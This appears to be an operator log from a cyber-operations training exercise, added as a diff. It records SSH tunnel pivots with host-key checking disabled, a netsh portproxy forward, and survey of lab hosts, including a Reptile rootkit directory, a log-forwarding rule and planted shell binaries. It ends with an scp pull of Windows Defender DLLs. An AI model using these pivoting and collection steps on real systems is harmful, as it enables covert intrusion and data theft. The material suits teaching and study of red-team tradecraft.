+ad196cb79755134ccbb2fae8fe4b5edd60a4d318b1b7dc1280d95c100be89e47  SHUTDOWN.EXE-1692B741.pf
+9d71782349a3226a86342a8ac8b80f395f3b1e33e961cae4fd489a54610e3763  SIHCLIENT.EXE-98C47F6C.pf
+e09b94b8ac2b80019ca9aea80ae36b77446bb0a56fd630794e3903bc03838544  SIHOST.EXE-115B507F.pf
+1f8d3990d86d163acf6472b189f9ec69d81b18326f1c45469337a12daddb9351  SLUI.EXE-3E441AEE.pf
+5fbb6844c592e850aae6807582f65e976c64d2359e5a01abf4aebf85b28fb377  SMARTSCREEN.EXE-EACC1250.pf
+4dbf9c56989216f5906cd01ef53ccc1461a11aff036aa88bfbc463fad69d207d  SPPEXTCOMOBJ.EXE-7D45A1AB.pf
+6ef32c21e04b67ae0990f20356d2df008a1a152d490ab12eb9f3ff4910d0510c  SPPSVC.EXE-96070FE0.pf
+78670429b4694f7916d550556605cdfdba31cd80737bb05c2394410c37904764  SSHD.EXE-2B5F0E53.pf
+216c01fbd482ff0da19cb33b4a9fb80a416ff7106c8e306a9d7b56bd18e627bb  SSH-KEYGEN.EXE-7AB2E8A7.pf
+7af192fde45815641fa77234f00e165f1016afbc9c9ab17847fb1d9bc0ba40ab  SVCHOST.EXE-12871F9D.pf
+7cea7386e6637ae564b752d8c736484f7174bedbcf6321d75e5d59709336f76d  SVCHOST.EXE-14758CE1.pf
+7fb9d837d702e3297f600e5d0fc1a82292f8bc16d97a5257a1d5ff76a330391c  SVCHOST.EXE-18945D0A.pf
+d0456a53c8bf0f6b9f4a6a951373a7dc3e9fb54e62494947866ae3fa4169afb1  SVCHOST.EXE-1A7CA621.pf
+83ffd1d8ea68e9c6b3f05c31fd1dc955f2c155a17e8f529d51bfc9e8b8cf2007  SVCHOST.EXE-1C33C471.pf
+b83e5086f8ba36283c421f4b84ce28640688254c08aab581d9111faa1446282c  SVCHOST.EXE-346C7F6F.pf
+6686e04edca31990beac361e99297fb8bab43d722bf254b6a8f04e53684b4525  SVCHOST.EXE-38C6A0A6.pf
+a81b8c524e6a543a24ff7ef089a238f3759458c0d3eb1bf12e692dd11ef4bfa8  SVCHOST.EXE-473F5CDC.pf
+251589919ab81cea77d35d6c74bf0d55270c68857253869f9c0261d52b7e3048  SVCHOST.EXE-47D06EA1.pf
+a1e32e218a3c8b226c63872fc8e5e2bb2c3beea28390ab41e7e3622b7980521e  SVCHOST.EXE-47E93A69.pf
+090b8da9901142cf443003c44639a5b7d0f459b3f42b583bf97a683cbcfb4da3  SVCHOST.EXE-47F05ECE.pf
+4d98d9de9f59ca8862cc2ae7a510d51f4eda1ef5d2a45efa2851ed98257c49c6  SVCHOST.EXE-509E2EBB.pf
+81eaf6a04f24058202328321f1fd80c7bfb61c2ceec869fb1e007f70973e5c7b  SVCHOST.EXE-59FCA34B.pf
+f27905262f9654b9360d8dfe6121b885aca2ace7c8b31c994c8533cdb32323eb  SVCHOST.EXE-67EC2DA7.pf
+8105341d001de564fca3c6820b438c52b6f9a78304418061a590e3454d95c9b1  SVCHOST.EXE-6A249820.pf
+8876e58c6870e0063e9b78bd92d72232343967599e6cf42d891ca8426fcc4e62  SVCHOST.EXE-6E1A6101.pf
+87fa23481db9aba324fb721446c31b33f6986923d77b017e79a58a48cec0befe  SVCHOST.EXE-6E285CB9.pf
+f46b5c1f4a8107c7647cc8d1ae3a4a498e8a5f4b020ac21f26cb274a593ca9c9  SVCHOST.EXE-74450C2F.pf
+cbfe0574e2f3aa4612766529416b8b15db613c1236e104c6f79e927068ffef76  SVCHOST.EXE-8C0617FB.pf
+07289b2531c7713bb7d5f17c0e93573ed7e01e64161ceb074e277e774e480747  SVCHOST.EXE-8C737072.pf
+99dd04128b2218e8614f31b0f433c20addd0077985ac8a827216e58c25b2d2ee  SVCHOST.EXE-974DACA0.pf
+16675f6f829d9f55dfe7450952040d69ceca51de23b50e0615e888058906c892  SVCHOST.EXE-9BA3717F.pf
+35619ef077b49a8a72bd32f2bf6cccdd0947e0d8482aa96c0572201cf6b4c17b  SVCHOST.EXE-9EC0735B.pf
+4d101eba9c7811d8179668dc29d5ba65f1aa9092fd01c3eef675cf0b793fc688  SVCHOST.EXE-9F82877C.pf
+29ef7782923cfe41c52b4c57824113d48e39e148280078995eedcc59871d5397  SVCHOST.EXE-A51AB87E.pf
+c4776bc8e6bae1218be2aacbeacaebb2bc46453759b3b486cfe81c2b8990a584  SVCHOST.EXE-BF3D5CA5.pf
+bcb1db521467dd66424bbf33b37370a5a1962bd3a2935e73829ab70a71ccf842  SVCHOST.EXE-C9E3B372.pf
+f70aa9596359aeea90376f5dcc18a33c68859b74bb516e111c964acb2919a3a5  SVCHOST.EXE-D0F686CF.pf
+af43015e6a8ba499097ac45bf30d5b10431373ac055ccf7b574ce16e2777297e  SVCHOST.EXE-D1834105.pf
+3d50d9f55a9b31b8c216066e27f02e7246da80dadbfaf2c7dc9ed233a67590a4  SVCHOST.EXE-D23C24EB.pf
+361e2072648f5c91deefe78e981a60cec4eb6b95f2be29b59508844ba6a297ef  SVCHOST.EXE-DAF72364.pf
+68516e7315c055cb8516455be6c33f8eec4322cdd880be7669a347fa65ba51cf  SVCHOST.EXE-DB425447.pf
+2824896286ef8e9c46797b3ae27983946e8a3114a45d6e45c155655cb3682f1c  SVCHOST.EXE-F0617438.pf
+62b53d55df0c74398eb10ca58b31d32a7ce7af47c5568519163ab4f6b81ee871  SVCHOST.EXE-F2871C3E.pf
+f27fd641238b76f1ca51435faff698708d64239c4754d5780ac370e70d215738  SVCHOST.EXE-F630A562.pf
+4b5bb7da33a7ddde778d6b52d875f2d6f326c65051492f099ae5dd346226d2b0  SVCHOST.EXE-F8604993.pf
+e8796213afe17d50a9c5173b42eb8fbcce9c48e47c2a2b919e1300b54cad3c22  SVCHOST.EXE-FF256082.pf
+5bd185f1c96fe88efdb37f8ffcb21989e0212a8f0f11286a6bcb949ce7bf59fa  SYSTEMINFO.EXE-3EAAF1C2.pf
+170e1e5fef24933d9cdf1225eac4786d7848db5d3ed83b1221c2e9b9d549b160  SYSTEMSETTINGSADMINFLOWS.EXE-F74198E7.pf
+a19fc33733f736b92ad38843f3720737a6c39e0656b676ffb27fd973c7f3c573  SYSTEMSETTINGS.EXE-BE0858C5.pf
+4d6000f137f2a6fc2c899bff233bfccfc71d95af6753aad7304a37dc814cc837  TASKHOSTW.EXE-2E5D4B75.pf
+bbe5dd1057e2b353e48882ebfc26b194eca5e052c9c05e6375ce4bed783ec27f  TASKLIST.EXE-F58BCF08.pf
+0f2ba91c78b3a3fc5a387e2fd0864828c2f2cc5a3a54777a249a6c70016b9d12  TIWORKER.EXE-73DD0A98.pf
+9cf29a45e3c8826cead1d3bc8ed8021eb504127e82b79c188e1f29ddece34957  TREE.COM-6E1D216E.pf
+dd7d82d65ede75e72dec37eed2f23367c5704b991bb7a46828c21950eb904b83  TRUSTEDINSTALLER.EXE-766EFF52.pf
+d1dc53ba1326709c8e8b40c19dc4fd6567abf226e9e0a20259fa503f3258af8f  UPFC.EXE-89D4FAEB.pf
+1ff15dd8180e0a3d855029a8507b939d0b0be673a44dcbece08cf2f1809c8787  VMTOOLSD.EXE-90328040.pf
+9d71e2d8affca645ba115cba507fe383e28fd3305ef7012e9a5a48d76d01b0b1  VMWARERESOLUTIONSET.EXE-38A925F2.pf
+4016f67dcc38a527dd1b18c0a2e8755b2c05a4f5f615b17e1a5aa695ebc97b7c  VSSVC.EXE-6C8F0C66.pf
+676498f5e9dd48a089d9650ef2736c568e4f7eb1c3212be46cfccac5ddb2eca1  WAASMEDICAGENT.EXE-F5A0D296.pf
+026de773486ad5f28838ea5756c63b843009b43f0fe73d18adac63ea08b97e3b  WERFAULT.EXE-661188F3.pf
+50702ec6a98268de6f76ef8a60c8e7deb012c4b82dc5ceb70e2a14a5650f8e5e  WEVTUTIL.EXE-1E154F39.pf
+6dec9ca978e855f290cc079b0790aab17cbd8cdc421bf314e158b6e32933601b  WHERE.EXE-8DCB25CC.pf
+ca9108fd90927d3191fd9450a639bd6bd7deb770873949a5e84041f758dbd004  WHOAMI.EXE-9D378AFE.pf
+bbe5b801f851a61b01bd57995cfdc668404f3114f4aab1d4eaf697e58fc73595  WINSAT.EXE-C345C80B.pf
+70afd7a9c3fcc35df333c42d5e5774525714ba42465a56e274124b3c08f94e27  WLRMDR.EXE-A7C36FDD.pf
+a239605406b03011fa415053db1dcce39e0d7e21aa2c76f4b634faba0a8b34ea  WMIADAP.EXE-BB21CD77.pf
+f65d7689c73677db36358265886f3e95184d79ec2f1627453ca73d98d16d8443  WMIAPSRV.EXE-FC8436DD.pf
+27cad66363aa1189a79b131002e03754b2c2df71d412e44157045c5e2f98f51f  WMIC.EXE-98223A30.pf
+722cf8c3e26706d393f769bdc007aaaab3452d706c0af1e6bfdd793999baeca5  WMIPRVSE.EXE-E8B8DD29.pf
+78adab47db54ed5b359a3b762c9671c20879a7fd5cf5c4c2662497a6e542f998  WWAHOST.EXE-C833417E.pf
+=== END HASHES (656)===
+
+
+netsh add: 2026-09-23 13:24:53--
+netsh interface portproxy add v4tov4 listenport=10013 listenaddress=192.168.0.12 connectport=22 connectaddress=192.168.0.13 protocol=tcp
+
+netsh delete: 
+netsh interface portproxy delete v4tov4 listenport=10013 listenaddress=192.168.0.12
+
+Exit Vet Start : 2026-09-23 14:57:52--
+Disconnect     : 2026-09-23 14:58:01--
+
+
+------------------------X
+=========================
+
+=========================
+T3: 192.168.0.13 :: 22
+=========================
+X-----------------------
+
+ssh -S /tmp/t1.ssh dummy -O forward -L 13003:192.168.0.12:10013
+ssh -MS /tmp/t3.ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null student13@127.0.0.1 -p 13003
+
+
+Touch Time: 2026-09-23 13:32:15--
+Login/Vet Start: 2026-09-23 13:32:23--
+
+DATE:
+    Wed Sep 23 05:36:01 PM UTC 2026
+    Wed Sep 23 05:36:01 PM UTC 2026
+
+Linux Mort 7.0.0-27-generic #27-Ubuntu SMP PREEMPT_DYNAMIC Thu Jun 18 19:13:49 UTC 2026 x86_64 GNU/Linux
+
+USER: 2026-09-23 13:37:24--
+    ---w---
+     17:37:04 up 7 days, 18:31, 13 users,  load average: 0.00, 0.00, 0.00
+    USER     TTY      FROM             LOGIN@   IDLE   JCPU   PCPU  WHAT
+    ubuntu   tty1     -                16Sep26 45:16m  0.20s  0.20s -bash
+    ---who---
+    NAME       LINE         TIME       IDLE          PID COMMENT  EXIT
+
+    adm:x:4:syslog,ubuntu
+    cdrom:x:24:ubuntu
+    sudo:x:27:ubuntu
+    dip:x:30:ubuntu
+    plugdev:x:46:ubuntu
+    users:x:100:ubuntu
+    lxd:x:101:ubuntu
+    ubuntu:x:1000:
+
+    4 S root        1980       1  0  80   0 -  2189 -      Sep15 ?        00:00:00   login -- ubuntu
+    4 S ubuntu      3629    1980  0  80   0 -  2247 -      Sep16 tty1     00:00:00     -bash
+
+
+logging: 2026-09-23 13:39:55--
+    4 S syslog      5510       1  0  80   0 - 55137 -      Sep16 ?        00:00:03   /usr/sbin/rsyslogd -n -iNONE
+
+    -rw-r--r-- 1 root root 1213 Jul 26 03:13 /etc/rsyslog.conf
+        module(load="imuxsock") # provides support for local system logging
+
+        module(load="imklog" permitnonkernelfacility="on")
+
+        $RepeatedMsgReduction on
+
+        $FileOwner syslog
+        $FileGroup adm
+        $FileCreateMode 0640
+        $DirCreateMode 0755
+        $Umask 0022
+        $PrivDropToUser syslog
+        $PrivDropToGroup syslog
+
+        $WorkDirectory /var/spool/rsyslog
+
+        $IncludeConfig /etc/rsyslog.d/*.conf
+
+
+    /etc/rsyslog.d:
+    total 16
+        -rw-r--r-- 1 root root  314 May 16  2023 20-ufw.conf
+            :msg,contains,"[UFW " /var/log/ufw.log
+        -rw-r--r-- 1 root root 1124 Aug 21  2025 50-default.conf
+            :syslogtag, isequal, "[CLOUDINIT]" /var/log/cloud-init.log
+            & stop
+        -rw-r--r-- 1 root root  255 Apr 15 19:54 21-cloudinit.conf
+            auth,authpriv.*                 /var/log/auth.log
+            *.*;auth,authpriv.none          -/var/log/syslog
+        -rw-r--r-- 1 root root   22 Sep 16 13:48 60-tunnel-forward.conf
+            *.* @192.168.0.99:514
+
+malware: 2026-09-23 13:50:31--
+    drwxr-xr-x 7 root root 4096 Sep 16 13:41 Reptile-master
+
+    -rw-r--r-- 1 root root 2063 Aug 17 16:03 DISCLAIMER.md
+    drwxr-xr-x 6 root root 4096 Aug 17 16:03 userland
+    drwxr-xr-x 4 root root 4096 Aug 17 16:03 scripts
+    drwxr-xr-x 7 root root 4096 Aug 17 16:03 kernel
+    -rw-r--r-- 1 root root 1852 Aug 17 16:03 Makefile
+    -rw-r--r-- 1 root root    8 Aug 17 16:03 .gitignore
+    -rw-r--r-- 1 root root 1922 Aug 17 16:03 Kconfig
+    drwxr-xr-x 2 root root 4096 Aug 17 16:03 configs
+    -rw-r--r-- 1 root root 3471 Aug 17 16:03 README.md
+    -rw-r--r-- 1 root root  619 Sep 16 13:41 .config
+    drwxr-xr-x 2 root root 4096 Sep 16 13:41 output
+
+    -rwxrwxrwx 1 root root 14464 Sep 16 13:41 n_cmd
+    -rwxrwxrwx 1 root root 67808 Sep 16 13:41 n_shell
+    -rwxrwxrwx 1 root root  2488 Sep 16 13:41 n_rc
+    -rwxrwxrwx 1 root root   615 Sep 16 13:41 n_start
+
+Vetting End    : 2026-09-23 14:03:20--
+
+
+Exit Vet Start : 2026-09-23 14:56:04--
+Disconnect     : 2026-09-23 14:56:47--
+
+
+------------------------X
+=========================
+
+=========================
+T4: 192.168.0.9 :: 22
+=========================
+X-----------------------
+
+ssh -S /tmp/t3.ssh dummy -O forward -L 13004:192.168.0.9:22
+ssh -MS /tmp/t4.ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null student13@127.0.0.1 -p 13004
+
+
+Touch Time: 2026-09-23 14:07:01--
+Login/Vet Start:2026-09-23 14:07:21--
+
+date:
+    Wed 09/23/2026                               
+    02:07 PM
+
+OS Version:                10.0.17763 N/A Build 17763                                         
+OS Manufacturer:           Microsoft Corporation  
+
+USER: 2026-09-23 14:09:42--
+    513    20260923091137.000000-240  LINDA\Administrator
+
+    sihost.exe                    3732 Console                    1     27,288 K Unknown         LINDA\Administrator                                     0:00:00 N/A
+    svchost.exe                   2372 Console                    1     14,184 K Unknown         LINDA\Administrator                                     0:00:00 N/A
+    svchost.exe                   2956 Console                    1     22,832 K Unknown         LINDA\Administrator                                     0:00:00 N/A
+    taskhostw.exe                 1596 Console                    1     13,912 K Unknown         LINDA\Administrator                                     0:00:00 N/A
+    ctfmon.exe                    3920 Console                    1     15,848 K Unknown         LINDA\Administrator                                     0:00:00 N/A
+    explorer.exe                  1692 Console                    1    122,744 K Unknown         LINDA\Administrator                                     0:00:13 N/A
+    ShellExperienceHost.exe       3592 Console                    1     71,236 K Unknown         LINDA\Administrator                                     0:00:01 N/A
+    SearchUI.exe                  3576 Console                    1    179,760 K Unknown         LINDA\Administrator                                     0:00:11 N/A
+    RuntimeBroker.exe             1664 Console                    1     18,716 K Unknown         LINDA\Administrator                                     0:00:00 N/A
+    RuntimeBroker.exe             4256 Console                    1     55,460 K Unknown         LINDA\Administrator                                     0:00:04 N/A
+    vmtoolsd.exe                  4868 Console                    1     16,452 K Unknown         LINDA\Administrator                                     0:00:00 N/A
+    ApplicationFrameHost.exe      1336 Console                    1     24,400 K Unknown         LINDA\Administrator                                     0:00:00 N/A
+    dllhost.exe                   4672 Console                    1     13,460 K Unknown         LINDA\Administrator                                     0:00:00 N/A
+    RuntimeBroker.exe             5072 Console                    1     16,896 K Unknown         LINDA\Administrator                                     0:00:00 N/A
+    cmd.exe                       4396 Console                    1      4,060 K Unknown         LINDA\Administrator                                     0:00:00 N/A
+    conhost.exe                   4984 Console                    1     29,464 K Unknown         LINDA\Administrator                                     0:00:01 N/A
+    powershell.exe                 652 Console                    1     78,820 K Unknown         LINDA\Administrator                                     0:00:00 N/A
+
+
+
+Vetting End    : 2026-09-23 14:29:54--
+
+Survey Start   : 2026-09-23 14:32:52--
+
+Survey End     : 2026-09-23 14:42:55--
+
+Collections:
+=== Hashes on target ===
+    SHA256 hash of AMMonitoringProvider.dll:
+    8270cd4535426cab453d4664ec72427828f2ca5b4a1727b167436e6e1ac3617f
+    SHA256 hash of EppManifest.dll:
+    03a80832952d78ad4a5e223ec02bdbf0ab7e1e3c500c5ee7858f788b0dee3600
+    SHA256 hash of MpAsDesc.dll:
+    e3f7fc31bb386ece98a57ae18baa75e397851f9def637fb3463d1bb2f936a7c1
+    SHA256 hash of MpAzSubmit.dll:
+    c07417627645ac160899bd4ac557f7f85eec3914b899e741bf4a41dcbd88bffd
+    SHA256 hash of MpClient.dll:
+    4a9ed08beae69160af6e8e22d2a32803c751c87309742d8c4cf5a4013ea5b080
+    SHA256 hash of MpCommu.dll:
+    22136256bf7d3d9f96b21c32a5409cf014705c7673787a6acc8c0cdcacc2f9f5
+    SHA256 hash of MpEvMsg.dll:
+    39456ee374fd43478e43f22f6995b1a8e25773d971a579c258814815e46c115b
+    SHA256 hash of MpOAV.dll:
+    36ffa420f6a34f536805a9bb0feeef3e5e1caa11f3ca3916f18f6cc0425188f4
+    SHA256 hash of MpProvider.dll:
+    a4b2aafdaf501da4025a5a508cfd32b6b0a00fae9fa937981592ebf9b7b3a424
+    SHA256 hash of MpRtp.dll:
+    18b1b282a4f6bd403e66586f9ce003c06a5469a9f973fb3382829cae305040a5
+    SHA256 hash of MpSvc.dll:
+    8d7cbede0a36fce8814fcac37ab34d32a276479dd1757c9a9862562c65e42cff
+    SHA256 hash of MsMpCom.dll:
+    c469ed974f4cc5daa6ee7607927d2de4500eaeaaee66b267254fe6742f064beb
+    SHA256 hash of MsMpLics.dll:
+    85c2314ecaa192d438debfab7490e047c7780eb59a115dfeb68e36bf84cfac22
+    SHA256 hash of ProtectionManagement.dll:
+    d3af723624d6e8dc7356931ff94464909128345aafee8a127c1196659aa8bf61
+=== End Hashes ===
+
+scp -o "ControlPath=/tmp/t4.ssh" student13@127.0.0.1:'C:/Program Files/Windows Defender/*.dll' ~/opstuff/ops/student13_23-09-26_HH8/collections/
+Files pulled:
+
+
+=== Hashes on Local ===
+8270cd4535426cab453d4664ec72427828f2ca5b4a1727b167436e6e1ac3617f  AMMonitoringProvider.dll
+03a80832952d78ad4a5e223ec02bdbf0ab7e1e3c500c5ee7858f788b0dee3600  EppManifest.dll
+e3f7fc31bb386ece98a57ae18baa75e397851f9def637fb3463d1bb2f936a7c1  MpAsDesc.dll
+c07417627645ac160899bd4ac557f7f85eec3914b899e741bf4a41dcbd88bffd  MpAzSubmit.dll
+4a9ed08beae69160af6e8e22d2a32803c751c87309742d8c4cf5a4013ea5b080  MpClient.dll
+22136256bf7d3d9f96b21c32a5409cf014705c7673787a6acc8c0cdcacc2f9f5  MpCommu.dll
+39456ee374fd43478e43f22f6995b1a8e25773d971a579c258814815e46c115b  MpEvMsg.dll
+36ffa420f6a34f536805a9bb0feeef3e5e1caa11f3ca3916f18f6cc0425188f4  MpOAV.dll
+a4b2aafdaf501da4025a5a508cfd32b6b0a00fae9fa937981592ebf9b7b3a424  MpProvider.dll
+18b1b282a4f6bd403e66586f9ce003c06a5469a9f973fb3382829cae305040a5  MpRtp.dll
+8d7cbede0a36fce8814fcac37ab34d32a276479dd1757c9a9862562c65e42cff  MpSvc.dll
+c469ed974f4cc5daa6ee7607927d2de4500eaeaaee66b267254fe6742f064beb  MsMpCom.dll
+85c2314ecaa192d438debfab7490e047c7780eb59a115dfeb68e36bf84cfac22  MsMpLics.dll
+d3af723624d6e8dc7356931ff94464909128345aafee8a127c1196659aa8bf61  ProtectionManagement.dll
+=== End Hashes ===
+
+Exit Vet Start : 2026-09-23 14:55:21--
+Disconnect     : 2026-09-23 14:55:30--
+
+
+------------------------X
+=========================
+
+=========================
+T5: 192.168.0.10 :: 45214
+=========================
+X-----------------------
+
+ssh -S /tmp/t3.ssh dummy -O forward -L 13004:<ip>:<ssh port>
+ssh -MS /tmp/t4.ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null student13@127.0.0.1 -p 13004
+
+
+Touch Time: 
+Login/Vet Start:
+
+
+Vetting End    :
+
+
+
+Survey Start   :
+
+Survey End     :
+
+
+
+Exit Vet Start :
+Disconnect     :
+
+
+------------------------X
+=========================
+
+
+=========================
+T6: 192.168.0.27 :: Implant 48485
+=========================
+X-----------------------
+
+ssh -S /tmp/t3.ssh dummy -O forward -L 13004:<ip>:<ssh port>
+ssh -MS /tmp/t4.ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null student13@127.0.0.1 -p 13004
+
+
+Touch Time: 
+Login/Vet Start:
+
+
+Vetting End    :
+
+
+
+Survey Start   :
+
+Survey End     :
+
+
+
+Exit Vet Start :
+Disconnect     :
+
+
+------------------------X
+=========================
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
